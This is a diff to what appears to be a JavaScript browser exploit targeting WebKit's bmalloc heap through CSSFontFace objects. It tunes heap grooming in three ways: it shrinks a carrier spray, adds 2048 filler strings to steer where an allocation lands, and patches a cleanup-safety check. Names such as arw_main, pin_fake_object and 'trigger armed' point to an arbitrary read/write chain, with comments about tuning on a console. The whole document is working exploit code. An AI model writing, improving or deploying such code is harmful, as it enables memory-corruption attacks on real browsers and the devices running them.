@@ -1,10 +1,19 @@
 //#region Constants
-const FACE_CARRIER_COUNT = 2000;
+// Was 2000; winner carrier index maxes at ~63 (reclaim lottery, not calibration input),
+// so 64..1999 were pure footprint (~0.55MB + ~1744 GC objects/load) churning the page pool
+// and pushing the victim to chunk edges (the CAL_TARGET_CHUNK_BOUNDARY failure). 256 = ~4x margin.
+const FACE_CARRIER_COUNT = 256;
 // Runtime geometry variant: default is the tuned 1700-pair lottery chain.
 // Set window.PAIR_VARIANT='small' for the 1200-pair memory experiment.
 const VARIANT_SMALL = typeof globalThis !== 'undefined' && globalThis.PAIR_VARIANT === 'small';
 const STREAM_PAIR_COUNT = VARIANT_SMALL ? 1200 : 1700;
 const STRING_CHAR_COUNT = 60;
+// Pre-load 0x50-class groom count: fills the nearly-full bmalloc chunk tail before the
+// CSSFontFace m_clients table is drawn, so it lands in a fresh chunk INTERIOR instead of
+// the last page (which trips CAL_TARGET_CHUNK_BOUNDARY — page0 would cross into the next,
+// unpopulated chunk). Window-overridable for on-console tuning.
+const CAL_GROOM_COUNT = (typeof globalThis !== 'undefined' && globalThis.CAL_GROOM_COUNT) || 2048;
+const cal_groom = [];
 const HASH_TABLE_OFFSET = 28;
 const HASH_TABLE_SIZE = 0x00400000;
 
@@ -1969,7 +1978,11 @@ function run_preplaced_graph(idx, plan) {
       cleanup_base4 = exact_baseline(dash_words(idx + 4));
       cleanup_base5 = exact_baseline(dash_words(idx + 5));
       cleanup_source = bytes_equal(source_host_before, source_host_after);
-      cleanup_marker = bytes_equal(marker_expected, marker_after);
+      // marker_expected is only set deep in the main try (after calibration); an early
+      // calibration miss leaves it null, making bytes_equal structurally fail -> false
+      // PACKED_CLEANUP_UNSAFE. cleanup_carrier already byte-compares the full carrier
+      // (incl. the marker region), so fall back to it when marker_expected is null.
+      cleanup_marker = marker_expected === null ? cleanup_carrier : bytes_equal(marker_expected, marker_after);
       cleanup_safe = cleanup_carrier && cleanup_base4 && cleanup_base5 && stable && cleanup_source && cleanup_marker;
     }
   } catch (e2) {
@@ -2339,6 +2352,14 @@ function pin_fake_object() {
 
 async function arw_main() {
   if (!check_environment()) return userland_done;
+  // Bias the 0x50 free list: occupy the stuck chunk tail with retained fillers so
+  // probe_face's m_clients table (allocated inside init_fontface) draws from a chunk
+  // interior, not the last page. Cheap vs the FACE_CARRIER_COUNT we just cut.
+  for (let g = 0; g < CAL_GROOM_COUNT; g++) {
+    const f = new Array(STRING_CHAR_COUNT);
+    for (let c = 0; c < STRING_CHAR_COUNT; c++) f[c] = 0x41 + (c & 15);
+    cal_groom.push(String.fromCharCode.apply(null, f));
+  }
   if (!init_fontface()) return userland_done;
 
   logger.info('trigger armed');
